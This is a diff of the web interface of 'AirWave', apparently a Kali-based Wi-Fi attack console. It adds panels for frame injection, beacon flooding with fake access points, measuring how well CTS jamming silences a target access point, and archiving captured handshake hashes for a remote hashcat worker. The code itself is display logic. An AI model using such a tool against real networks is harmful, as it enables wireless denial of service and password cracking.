+  const modeText = labMode === 'active' ? ('主动注入 · ' + labFrameName(frame)) : '被动观测';
+  document.getElementById('lab-status').innerHTML = '<span class="spinner"></span> ' + modeText + ' · 正在准备 CH ' + channel + '...';
+  document.getElementById('lab-summary').textContent = '';
+  document.getElementById('lab-assessment').innerHTML = '';
+  document.getElementById('lab-frames').innerHTML = '';
+  document.getElementById('lab-events').innerHTML = '';
+  document.getElementById('lab-txlog').innerHTML = '';
+  document.getElementById('lab-responses').innerHTML = '';
+  document.getElementById('lab-progress-wrap').style.display = 'block';
+  document.getElementById('lab-progress-bar').style.width = '0%';
+  if (labPoller) clearInterval(labPoller);
+  labPoller = setInterval(pollLab, 1000);
+  pollLab();
+}
+
+async function pollLab() {
+  let data;
+  try {
+    const r = await fetch(labAssessMode ? '/api/lab/assess/status' : '/api/lab/status', {cache: 'no-store'});
+    data = await r.json();
+  } catch (e) { return; }
+  if (labAssessMode) renderLabAssessment(data);
+  else renderLab(data);
+  if (data.status === 'done' || data.status === 'error') {
+    labRunning = false;
+    if (labPoller) clearInterval(labPoller);
+    labPoller = null;
+    const stopBtn = document.getElementById('lab-stop-btn');
+    if (stopBtn) stopBtn.style.display = 'none';
+    const btn = document.getElementById('lab-btn');
+    if (btn) {
+      const c = labCapMeta(labSelectedFrame);
+      btn.disabled = labSelectedFrame === 'prins';
+      btn.textContent = labSelectedFrame === 'prins' ? '本机不支持 PrInS' : ('开始 ' + (c.name || '检测'));
+    }
+    if (data.mode) { labMode = data.mode; }
+  }
+}
+
+function renderLabAssessment(data) {
+  if (!data || !data.status) return;
+  const running = data.status === 'running' || data.status === 'starting';
+  const base = data.baseline || {};
+  const during = data.during || {};
+  const after = data.after || {};
+  const loss = data.loss_pct;
+  const statusEl = document.getElementById('lab-status');
+  if (statusEl) {
+    statusEl.innerHTML = (running ? '<span class="spinner"></span> ' : '')
+      + '同信道压制评估 · CH ' + (data.channel || '-') + ' · ' + (labPhaseText(data.phase) || data.status);
+  }
+  const bar = document.getElementById('lab-progress-bar');
+  if (bar) bar.style.width = Math.max(0, Math.min(100, Number(data.progress || 0))) + '%';
+  const sum = document.getElementById('lab-summary');
+  if (sum) {
+    sum.innerHTML = data.verdict
+      ? '<b style="color:' + (loss >= 50 ? '#f87171' : (loss >= 20 ? '#fbbf24' : '#4ade80')) + ';">'
+        + escapeHtml(data.verdict) + '</b>'
+        + (loss === null || loss === undefined ? '' : ' · 目标 AP Beacon 丢失率 ' + loss + '%')
+      : '';
+  }
+  const box = document.getElementById('lab-assessment');
+  if (!box) return;
+  const row = (name, b, d, a, unit) => '<tr>'
+    + '<td style="padding:6px 8px;border-bottom:1px solid var(--border);color:var(--text2);">' + name + '</td>'
+    + '<td style="padding:6px 8px;border-bottom:1px solid var(--border);text-align:right;">' + (b || 0) + unit + '</td>'
+    + '<td style="padding:6px 8px;border-bottom:1px solid var(--border);text-align:right;color:#22d3ee;font-weight:600;">' + (d || 0) + unit + '</td>'
+    + '<td style="padding:6px 8px;border-bottom:1px solid var(--border);text-align:right;">' + (a || 0) + unit + '</td>'
+    + '</tr>';
+  box.innerHTML = '<div style="font-size:13px;font-weight:600;margin-bottom:7px;">基线 / 压制中 / 恢复后</div>'
+    + '<table style="width:100%;border-collapse:collapse;font-size:12px;">'
+    + '<tr style="color:var(--text3);"><td style="padding:6px 8px;">指标</td>'
+    + '<td style="padding:6px 8px;text-align:right;">基线</td>'
+    + '<td style="padding:6px 8px;text-align:right;color:#22d3ee;">压制中</td>'
+    + '<td style="padding:6px 8px;text-align:right;">恢复后</td></tr>'
+    + row('信道 Beacon 速率', base.beacon_rate, during.beacon_rate, after.beacon_rate, ' /s')
+    + row('目标 AP Beacon 速率', base.target_rate, during.target_rate, after.target_rate, ' /s')
+    + row('信道内唯一 BSSID', base.unique_bssids, during.unique_bssids, after.unique_bssids, '')
+    + '</table>'
+    + '<div style="font-size:11px;color:var(--text2);margin-top:7px;line-height:1.7;">'
+    + '压制方式：' + escapeHtml(((data.target || {}).engine || 'cts').toUpperCase())
+    + ((data.occupancy || {}).fps ? ' · ' + data.occupancy.fps + ' 帧/秒' : '')
+    + ((data.occupancy || {}).nav_coverage_pct !== undefined ? ' · NAV 覆盖 ' + data.occupancy.nav_coverage_pct + '%' : '')
+    + ((data.occupancy || {}).airtime_pct !== undefined ? ' · 估算占空 ' + data.occupancy.airtime_pct + '%' : '')
+    + ' · 目标 AP：' + escapeHtml((data.target || {}).bssid || '未指定（仅统计信道）')
+    + ' · 压制 SSID：' + (data.ssids_count || 0) + ' 条 · 时长 ' + (data.seconds || 0) + ' 秒'
+    + (data.error ? '<br><span style="color:#f87171;">' + escapeHtml(data.error) + '</span>' : '')
+    + '<br>判定基于目标 AP 的 Beacon 存活；客户端 Ping/吞吐需要第二台同信道 STA 验证。'
+    + '</div>';
+}
+
+function labPhaseText(phase) {
+  const map = {
+    starting: '准备中', capturing: '抓包中', probing: '发送 Probe 中',
+    injecting: '发送帧中', parsing: '解析中', done: '完成', error: '失败'
+  };
+  return map[phase] || (phase || '运行中');
+}
+
+function renderLab(data) {
+  if (!data || !data.status) return;
+  const statusEl = document.getElementById('lab-status');
+  const sumEl = document.getElementById('lab-summary');
+  const frameEl = document.getElementById('lab-frames');
+  const eventEl = document.getElementById('lab-events');
+  const txEl = document.getElementById('lab-txlog');
+  const respEl = document.getElementById('lab-responses');
+  const wrap = document.getElementById('lab-progress-wrap');
+  const bar = document.getElementById('lab-progress-bar');
+  const mode = data.mode || labMode;
+  const target = data.target || {};
+  const s = data.summary || {};
+  const elapsed = Number(data.elapsed || 0);
+  const secs = Number(data.seconds || 0);
+  const sent = Number(data.sent || 0);
+  const responses = Array.isArray(data.responses) ? data.responses : [];
+  const txLog = Array.isArray(data.tx_log) ? data.tx_log : [];
+  const errors = Array.isArray(data.send_errors) ? data.send_errors : [];
+  const total = Number(s.total || 0);
+  const running = data.status === 'running' || data.status === 'starting';
+
+  let progress = Number(data.progress);
+  if (!Number.isFinite(progress)) {
+    progress = secs > 0 ? Math.min(100, Math.round(elapsed / secs * 100)) : 0;
+  }
+  if (data.status === 'done') progress = 100;
+  if (wrap) wrap.style.display = (running || data.status === 'done') ? 'block' : 'none';
+  if (bar) {
+    bar.style.width = Math.max(0, Math.min(100, progress)) + '%';
+    bar.style.background = data.status === 'error'
+      ? 'linear-gradient(90deg,#f87171,#ef4444)'
+      : 'linear-gradient(90deg,#22d3ee,#3b82f6)';
+  }
+
+  if (running) {
+    const info = mode === 'active'
+      ? ('已发送 ' + sent + ' 帧 · 响应 ' + responses.length
+         + ((data.frame || '') === 'beacon_flood'
+           ? (' · ' + ((target.engine === 'mdk4' || data.engine === 'mdk4') ? 'mdk4' : 'Scapy')
+              + ' · BSSID ' + (data.unique_bssids || 0) + ' · SSID ' + (data.unique_ssids || 0)) : ''))
+      : ('已抓 ' + total + ' 帧');
+    statusEl.className = 'status-box status-running';
+    statusEl.innerHTML = '<span class="spinner"></span> ' + labPhaseText(data.phase)
+      + ' · CH ' + esc(target.channel || '—') + ' · ' + info
+      + ' · ' + elapsed + '/' + (secs || '—') + ' 秒';
+  } else if (data.status === 'error') {
+    statusEl.className = 'status-box status-failed';
+    statusEl.innerHTML = '<span style="color:#f87171;">失败：' + esc(data.error || '未知错误') + '</span>';
+  } else {
+    statusEl.className = 'status-box status-success';
+    statusEl.innerHTML = '<span style="color:#4ade80;">完成 · '
+      + (mode === 'active' ? ('发送 ' + sent + ' 帧 / 响应 ' + responses.length) : (total + ' 帧'))
+      + ' / ' + (elapsed || secs || 0) + ' 秒</span>';
+  }
+
+  if (mode === 'active') {
+    const frameName = data.frame_label || s.frame || data.frame || 'Probe Request';
+    const isFlood = (data.frame || '') === 'beacon_flood';
+    const liveFps = data.fps == null ? '—' : data.fps;
+    const liveSsidRate = data.ssid_rate == null ? '—' : data.ssid_rate;
+    const liveSsidInterval = data.ssid_interval == null ? '—' : data.ssid_interval;
+    sumEl.innerHTML = '模式 <b>主动注入</b> · 帧 <b>' + esc(frameName) + '</b> · 目标 CH ' + esc(target.channel || '—')
+      + (isFlood ? ' · 引擎 <b>' + esc((target.engine === 'mdk4' || data.engine === 'mdk4') ? 'mdk4' : 'Scapy') + '</b>' : '')
+      + ' · 接口 ' + esc(data.iface || '—')
+      + '<br>写入成功 <b>' + sent + '</b> 帧 · 响应 <b>' + responses.length + '</b> 个'
+      + ' · 发送失败 ' + errors.length
+      + (isFlood ? (' · 唯一 BSSID <b>' + (data.unique_bssids || 0) + '</b> · 唯一 SSID <b>'
+          + (data.unique_ssids || 0) + '</b><br>实时 <b>' + liveFps + '</b> 帧/秒'
+          + ' · 发送侧唯一 SSID <b>' + liveSsidRate + '</b> 个/秒'
+          + ' · 单 SSID 刷新 <b>' + liveSsidInterval + '</b> 秒') : '')
+      + (Array.isArray(data.channel_errors) ? ' · 失败/跳过信道 ' + data.channel_errors.length : '');
+  } else {
+    sumEl.innerHTML = '模式 <b>被动观测</b> · 目标 CH ' + esc(target.channel || '—')
+      + ' · 管理 ' + (s.management || 0) + ' · 控制 ' + (s.control || 0) + ' · 数据 ' + (s.data || 0)
+      + '<br>Deauth <b>' + (s.deauth || 0) + '</b> · Disassoc <b>' + (s.disassoc || 0) + '</b> · Action <b>' + (s.action || 0) + '</b>'
+      + ' · Beacon ' + (s.beacon || 0) + ' · Probe Resp ' + (s.probe_response || 0)
+      + ' · RTS/CTS/ACK ' + (s.rts || 0) + '/' + (s.cts || 0) + '/' + (s.ack || 0)
+      + ' · BAR/BA ' + (s.bar || 0) + '/' + (s.ba || 0) + ' · PS-Poll ' + (s.ps_poll || 0);
+  }
+
+  renderLabAssessment(data);
+
+  const frames = data.frames || [];
+  if (mode === 'passive') {
+    frameEl.innerHTML = frames.length
+      ? '<table><thead><tr><th>帧类型</th><th>计数</th></tr></thead><tbody>' + frames.map(f => '<tr><td>' + esc(f.frame) + '</td><td>' + f.count + '</td></tr>').join('') + '</tbody></table>'
+      : (running ? '<div style="color:var(--text3);font-size:12px;">等待抓包...</div>' : '<div style="color:var(--text3);font-size:12px;">这段时间没有抓到可解析帧</div>');
+  } else {
+    frameEl.innerHTML = '';
+  }
+
+  const events = data.events || [];
+  if (mode === 'passive') {
+    eventEl.innerHTML = events.length
+      ? '<div style="font-size:13px;font-weight:500;margin-bottom:6px;">Deauth / Disassoc / Action 事件（最近 ' + events.length + ' 条）</div>'
+        + '<table><thead><tr><th>帧</th><th>源</th><th>目的</th><th>BSSID</th></tr></thead><tbody>'
+        + events.slice(-20).reverse().map(e => '<tr><td>' + esc(e.frame) + '</td><td style="font-family:var(--font-code);font-size:11px">' + esc(e.sa) + '</td><td style="font-family:var(--font-code);font-size:11px">' + esc(e.da) + '</td><td style="font-family:var(--font-code);font-size:11px">' + esc(e.bssid) + '</td></tr>').join('')
+        + '</tbody></table>'
+      : '<div style="color:var(--text3);font-size:12px;">' + (running ? '等待事件...' : '未观测到 Deauth / Disassoc / Action 帧') + '</div>';
+  } else {
+    eventEl.innerHTML = '<div style="color:var(--text3);font-size:12px;">'
+      + ((data.frame || 'probe') === 'probe'
+        ? '主动 Probe 只回收 Probe Response，不做 Deauth / Disassoc / Action 统计。'
+        : '主动帧注入不统计被动事件；结果看上方发送记录与失败信息。')
+      + '</div>';
+  }
+
+  if (mode === 'active') {
+    const rows = [];
+    txLog.forEach(ch => {
+      if (ch.targets && typeof ch.targets === 'object') {
+        Object.keys(ch.targets).forEach(t => rows.push({
+          channel: ch.channel, frame: ch.frame || 'Probe Request',
+          target: t, sent: ch.targets[t], errors: ch.errors || 0
+        }));
+      } else {
+        rows.push({
+          channel: ch.channel != null ? ch.channel : (target.channel || '—'),
+          frame: ch.frame || data.frame_label || data.frame || 'Frame',
+          target: ch.target || ch.sta || (data.sta || '—'),
+          sent: ch.sent || 0, errors: ch.errors || 0
+        });
+      }
+    });
+    txEl.innerHTML = rows.length
+      ? '<div style="font-size:13px;font-weight:500;margin-bottom:6px;">实际发送记录（写入成功 ≠ 空口被接收）</div>'
+        + '<table><thead><tr><th>信道</th><th>帧</th><th>目标</th><th>写入成功</th><th>失败</th></tr></thead><tbody>'
+        + rows.map(r => '<tr><td>' + r.channel + '</td><td>' + esc(r.frame) + '</td><td style="font-family:var(--font-code);font-size:11px">' + esc(r.target) + '</td><td>' + r.sent + '</td><td>' + r.errors + '</td></tr>').join('')
+        + '</tbody></table>'
+      : '<div style="color:var(--text3);font-size:12px;">' + (running ? '等待第一次发送...' : '没有发送记录') + '</div>';
+    const isProbe = (data.frame || 'probe') === 'probe';
+    const isFlood = (data.frame || '') === 'beacon_flood';
+    if (isFlood) {
+      const aps = Array.isArray(data.sample_aps) ? data.sample_aps : [];
+      respEl.innerHTML = aps.length
+        ? '<div style="font-size:13px;font-weight:500;margin-bottom:6px;">已写入空口的伪造 AP（' + aps.length + ' / ' + Number(data.unique_ssids || 0) + ' 个 SSID）'
+          + (data.engine === 'mdk4' ? ' · 引擎 mdk4' : ' · 引擎 Scapy')
+          + (data.sample_estimated ? ' · ' + data.sample_estimated + ' 个 BSSID 为展示补样' : '') + '</div>'
+          + '<div style="max-height:360px;overflow:auto;border:1px solid var(--border);border-radius:8px;">'
+          + '<table style="width:100%;border-collapse:collapse;"><thead><tr><th style="position:sticky;top:0;background:var(--bg2);">#</th><th style="position:sticky;top:0;background:var(--bg2);">SSID</th><th style="position:sticky;top:0;background:var(--bg2);">BSSID</th><th style="position:sticky;top:0;background:var(--bg2);">CH</th><th style="position:sticky;top:0;background:var(--bg2);">安全</th></tr></thead><tbody>'
+          + aps.map((a, i) => '<tr><td>' + (i + 1) + '</td><td>' + esc(a.ssid) + '</td><td style="font-family:var(--font-code);font-size:11px">' + esc(a.bssid) + '</td><td>' + (a.channel || '—') + '</td><td>OPN</td></tr>').join('')
+          + '</tbody></table></div>'
+          + '<div class="detail-note" style="margin-top:8px;line-height:1.6;">以上是本轮实际写入空口的 SSID/BSSID 样本。要在“扫描”页看到它们，需要让 airodump 在注入期间保持扫描同一信道；本页列表是发送侧的直接证据。</div>'
+        : '<div style="color:var(--text3);font-size:12px;">' + (running ? '等待第一帧写入...' : '没有可展示的 SSID 样本（本轮发送失败）') + '</div>';
+    } else if (isProbe) {
+      respEl.innerHTML = responses.length
+        ? '<div style="font-size:13px;font-weight:500;margin-bottom:6px;">Probe Response</div>'
+          + '<table><thead><tr><th>BSSID</th><th>SSID</th><th>信道</th><th>RSSI</th></tr></thead><tbody>'
+          + responses.map(r => '<tr><td style="font-family:var(--font-code);font-size:11px">' + esc(r.bssid) + '</td><td>' + esc(r.ssid || '<隐藏>') + '</td><td>' + (r.channel || '—') + '</td><td>' + (r.rssi == null ? '—' : r.rssi + ' dBm') + '</td></tr>').join('')
+          + '</tbody></table>'
+        : '<div style="color:var(--text3);font-size:12px;">' + (running ? '还没有收到 Probe Response' : '没有收到 Probe Response') + '</div>';
+    } else {
+      respEl.innerHTML = '<div style="color:var(--text3);font-size:12px;">当前帧类型不回收响应；只记录发送结果。</div>';
+    }
+  } else {
+    txEl.innerHTML = '';
+    respEl.innerHTML = '';
+  }
+}
+
+function renderLabAssessment(data) {
+  const el = document.getElementById('lab-assessment');
+  if (!el) return;
+  const running = data.status === 'running' || data.status === 'starting';
+  if (running) {
+    el.innerHTML = '<div class="detail-note" style="line-height:1.7;">运行中：上方计数每秒刷新；结束后这里给出成功率、唯一 BSSID/SSID 和结论。</div>';
+    return;
+  }
+  if (data.status === 'error') {
+    el.innerHTML = '<div class="detail-note warn" style="line-height:1.7;">结果评估：本轮失败，未形成有效发送记录。' + escapeHtml(data.error || '') + '</div>';
+    return;
+  }
+  const sent = Number(data.sent || 0);
+  const errs = Array.isArray(data.send_errors) ? data.send_errors.length : 0;
+  const total = sent + errs;
+  const rate = total ? (sent / total * 100).toFixed(1) : '0.0';
+  const mode = data.mode || labMode;
+  const frame = data.frame || '';
+  if (mode === 'passive') {
+    const s = data.summary || {};
+    const events = Array.isArray(data.events) ? data.events.length : 0;
+    el.innerHTML = '<div class="detail-note" style="line-height:1.75;"><b>结果评估：</b>捕获 '
+      + Number(s.total || 0) + ' 帧，Deauth ' + Number(s.deauth || 0) + '，Disassoc ' + Number(s.disassoc || 0)
+      + '，Action ' + Number(s.action || 0) + '，事件 ' + events + ' 条。'
+      + (events ? '空口上存在管理帧解除/切换事件。' : '本轮未观测到解除关联或 Action 事件。') + '</div>';
+    return;
+  }
+  const isFlood = frame === 'beacon_flood';
+  const verdict = isFlood
+    ? ('生成了 ' + Number(data.unique_bssids || 0) + ' 个唯一 BSSID / '
+       + Number(data.unique_ssids || 0) + ' 个唯一 SSID，实测 '
+       + (data.fps == null ? '—' : data.fps) + ' 帧/秒；这是发送侧证据，不等于客户端一定显示这些 AP。')
+    : (frame === 'probe'
+      ? ('收到 ' + (Array.isArray(data.responses) ? data.responses.length : 0) + ' 个 Probe Response；响应数为 0 不代表发送失败，可能是信道/时序/AP 不回应。')
+      : '本帧只证明 raw socket 写入成功，不能证明空口对端一定接收或产生预期状态变化。');
+  el.innerHTML = '<div class="detail-note" style="line-height:1.8;"><b>结果评估：</b>写入成功 '
+    + sent + ' 帧，失败 ' + errs + ' 次，写入成功率 <b>' + rate + '%</b>。<br>' + escapeHtml(verdict) + '</div>';
+}
+
+
+async function startPhyTest() {
+  if (isScanning) {
+    toast('先停止扫描，再做 PHY 带宽测试', 'warn');
+    return;
+  }
+  if (labRunning) {
+    toast('实验室检测运行中，等结束再做 PHY 带宽测试', 'warn');
+    return;
+  }
+  const channel = parseInt(document.getElementById('phy-channel').value || '36', 10);
+  const frames = parseInt(document.getElementById('phy-frames').value || '300', 10);
+  if (!channel) {
+    toast('请输入测试信道', 'warn');
+    return;
+  }
+  const btn = document.getElementById('phy-btn');
+  btn.disabled = true;
+  let r;
+  try {
+    r = await fetch('/api/phy/start', {
+      method: 'POST',
+      headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify({channel: channel, frames: frames})
+    });
+  } catch (e) {
+    btn.disabled = false;
+    toast('PHY 测试请求失败：' + e, 'error');
+    return;
+  }
+  const data = await r.json().catch(() => ({}));
+  if (!r.ok) {
+    btn.disabled = false;
+    toast(data.detail || data.error || 'PHY 测试启动失败', 'error');
+    return;
+  }
+  phyRunning = true;
+  const statusEl = document.getElementById('phy-status');
+  statusEl.className = 'status-box status-running';
+  statusEl.innerHTML = '<span class="spinner"></span> 正在切换 HT20 / HT40 / VHT20 / VHT40 / VHT80 · CH ' + channel + '...';
+  document.getElementById('phy-summary').textContent = '';
+  document.getElementById('phy-results').innerHTML = '';
+  if (phyPoller) clearInterval(phyPoller);
+  phyPoller = setInterval(pollPhy, 1000);
+  pollPhy();
+}
+
+async function pollPhy() {
+  let data;
+  try {
+    const r = await fetch('/api/phy/status', {cache: 'no-store'});
+    data = await r.json();
+  } catch (e) { return; }
+  renderPhy(data);
+  if (['done', 'mismatch', 'error'].includes(data.status)) {
+    phyRunning = false;
+    if (phyPoller) clearInterval(phyPoller);
+    phyPoller = null;
+    const btn = document.getElementById('phy-btn');
+    if (btn) btn.disabled = false;
+  }
+}
+
+function renderPhy(data) {
+  if (!data || !data.status) return;
+  if (data.status === 'idle') return;
+  const statusEl = document.getElementById('phy-status');
+  const sumEl = document.getElementById('phy-summary');
+  const resEl = document.getElementById('phy-results');
+  const results = Array.isArray(data.results) ? data.results : [];
+  const running = data.status === 'running' || data.status === 'starting';
+  const passed = results.filter(r => r.status === 'ok').length;
+  const failed = results.filter(r => r.status !== 'ok').length;
+  if (running) {
+    statusEl.className = 'status-box status-running';
+    statusEl.innerHTML = '<span class="spinner"></span> 正在测试 '
+      + (data.current ? esc(data.current) : 'PHY 宽度')
+      + ' · 已完成 ' + results.length + '/5 · CH ' + esc(data.channel || '—');
+  } else if (data.status === 'error') {
+    statusEl.className = 'status-box status-failed';
+    statusEl.innerHTML = '<span style="color:#f87171;">失败：' + esc(data.error || '未知错误') + '</span>';
+  } else if (data.status === 'mismatch') {
+    statusEl.className = 'status-box status-failed';
+    statusEl.innerHTML = '<span style="color:#fbbf24;">部分模式未通过 · ' + passed + '/5 正常 · 查看下表</span>';
+  } else {
+    statusEl.className = 'status-box status-success';
+    statusEl.innerHTML = '<span style="color:#4ade80;">完成 · ' + passed + '/5 模式通过 · '
+      + results.reduce((a, r) => a + Number(r.sent || 0), 0) + ' 帧发送</span>';
+  }
+  const restored = data.restored || {};
+  sumEl.innerHTML = '信道 <b>CH ' + esc(data.channel || '—') + '</b> · 每模式 <b>' + esc(data.frames || 0) + '</b> 帧'
+    + ' · 测试耗时 <b>' + esc(data.elapsed || 0) + '</b> s'
+    + ' · 通过 <b style="color:#4ade80">' + passed + '</b> / 失败 <b style="color:#f87171">' + failed + '</b>'
+    + (restored.ok ? '<br>结束后已恢复：CH ' + esc(restored.channel || '—') + ' / ' + esc(restored.width_mhz || 20) + ' MHz' : '')
+    + '<br><span style="color:var(--text3)">指标是 monitor 射频宽度 + raw 注入基线；VHT20/40 与 HT 同宽，VHT80 单独验证 80 MHz。</span>';
+  if (!results.length) {
+    resEl.innerHTML = running ? '<div style="color:var(--text3);font-size:12px;">等待第一种模式...</div>' : '';
+    return;
+  }
+  let html = '<table><thead><tr><th>模式</th><th>请求带宽</th><th>实际带宽</th><th>中心频率</th><th>发送 / 失败</th><th>pps</th><th>raw Mbps</th><th>判定</th></tr></thead><tbody>';
+  results.forEach(r => {
+    const center = r.center1_mhz ? (r.center1_mhz + ' MHz') : '—';
+    const center2 = r.center2_mhz ? (' / ' + r.center2_mhz + ' MHz') : '';
+    const verdict = r.status === 'ok'
+      ? '<span class="badge badge-green">通过</span>'
+      : '<span class="badge badge-red">' + esc(r.error || '未通过') + '</span>';
+    html += '<tr>'
+      + '<td style="font-family:var(--font-code);font-weight:600">' + esc(r.label || r.key) + '</td>'
+      + '<td>' + esc(r.requested_width || '—') + ' MHz</td>'
+      + '<td><b>' + esc(r.actual_width_mhz || '—') + '</b> MHz</td>'
+      + '<td style="font-family:var(--font-code);font-size:11px">' + esc(center + center2) + '</td>'
+      + '<td>' + esc(r.sent || 0) + ' / ' + esc(r.errors || 0) + '</td>'
+      + '<td>' + esc(r.pps || 0) + '</td>'
+      + '<td>' + esc(r.raw_mbps || 0) + '</td>'
+      + '<td>' + verdict + '</td>'
+      + '</tr>';
+  });
+  html += '</tbody></table>';
+  resEl.innerHTML = html;
+}
+
 // ---- 已知 WiFi ----
 async function loadKnown() {
   const r = await fetch('/api/known');
@@ -5376,14 +9560,19 @@ async function loadAssets() {
     list.innerHTML = '<div class="empty-state"><div class="icon">📁</div><div>暂无资产文件，攻击成功后自动归档</div></div>';
     return;
   }
-  let html = '<table><thead><tr><th>文件名</th><th>类型</th><th>大小</th><th>归档时间</th><th>操作</th></tr></thead><tbody>';
+  let html = '<table><thead><tr><th>文件名</th><th>类型</th><th>协议 / PMF</th><th>大小</th><th>归档时间</th><th>操作</th></tr></thead><tbody>';
   files.forEach(f => {
     const badge = f.type === '哈希文件'
       ? '<span class="badge badge-green">哈希</span>'
       : '<span class="badge badge-blue">抓包</span>';
+    const sec = (f.protocol || f.pmf)
+      ? (f.protocol ? '<span class="badge badge-blue" style="font-size:10px">' + escapeHtml(f.protocol) + '</span> ' : '')
+        + (f.pmf ? pmfLabel(f.pmf) : '')
+      : '<span style="color:var(--text3)">—</span>';
     html += '<tr>'
       + '<td style="font-family:var(--font-code);font-size:12px;">' + escapeHtml(f.name) + '</td>'
       + '<td>' + badge + '</td>'
+      + '<td>' + sec + '</td>'
       + '<td>' + f.size_human + '</td>'
       + '<td style="color:var(--text2);font-size:12px;">' + f.modified + '</td>'
       + '<td style="white-space:nowrap;">'
@@ -5433,6 +9622,8 @@ async function loadConfig() {
   const c = await r.json();
   document.getElementById('cfg-host').value = c.windows_host || '';
   document.getElementById('cfg-port').value = c.windows_port || 22;
+  document.getElementById('cfg-host-alt').value = c.windows_host_alt || '';
+  document.getElementById('cfg-port-alt').value = c.windows_port_alt || 6666;
   document.getElementById('cfg-user').value = c.windows_user || '';
   document.getElementById('cfg-password').value = c.windows_password || '';
   document.getElementById('cfg-hashcat').value = c.hashcat_path || '';
@@ -5454,6 +9645,8 @@ async function saveConfig() {
   const cfg = {
     windows_host: document.getElementById('cfg-host').value,
     windows_port: parseInt(document.getElementById('cfg-port').value) || 22,
+    windows_host_alt: document.getElementById('cfg-host-alt').value,
+    windows_port_alt: parseInt(document.getElementById('cfg-port-alt').value) || 6666,
     windows_user: document.getElementById('cfg-user').value,
     windows_password: document.getElementById('cfg-password').value,
     hashcat_path: document.getElementById('cfg-hashcat').value,
@@ -5484,6 +9677,8 @@ async function testWorker() {
   const cfg = {
     windows_host: document.getElementById('cfg-host').value,
     windows_port: parseInt(document.getElementById('cfg-port').value) || 22,
+    windows_host_alt: document.getElementById('cfg-host-alt').value,
+    windows_port_alt: parseInt(document.getElementById('cfg-port-alt').value) || 6666,
     windows_user: document.getElementById('cfg-user').value,
     windows_password: document.getElementById('cfg-password').value,
     hashcat_path: document.getElementById('cfg-hashcat').value,
@@ -5550,6 +9745,9 @@ async function testWorker() {
 
 // 初始化
 loadConfig();
+refreshRegdomain();
+// 启动时填充信道下拉：默认包含 DFS 52–144
+renderLabChannelOptions();
 </script>
 </body>
 </html>
@@ -5558,12 +9756,25 @@ loadConfig();
 if __name__ == "__main__":
     import uvicorn
     print("=" * 55)
-    print("  AirWave v0.6.10 已启动")
+    print("  AirWave v0.7.0 已启动")
     print("  Kali 本地:  http://127.0.0.1:8000")
     print("  局域网访问: http://<Kali-IP>:8000")
     print("  公网访问:   路由器映射 8000 端口 -> Kali")
     print("=" * 55)
+    try:
+        _stats = backfill_vendor_labels()
+        print(f"  厂商回填: AP {_stats['aps']} / 设备 {_stats['devices']}（变更 {_stats['changed']}）")
+    except Exception as _e:
+        print(f"  厂商回填跳过: {_e}")
     uvicorn.run(app, host="0.0.0.0", port=8000)
+
+
+
+
+
+
+
+
 
 
 
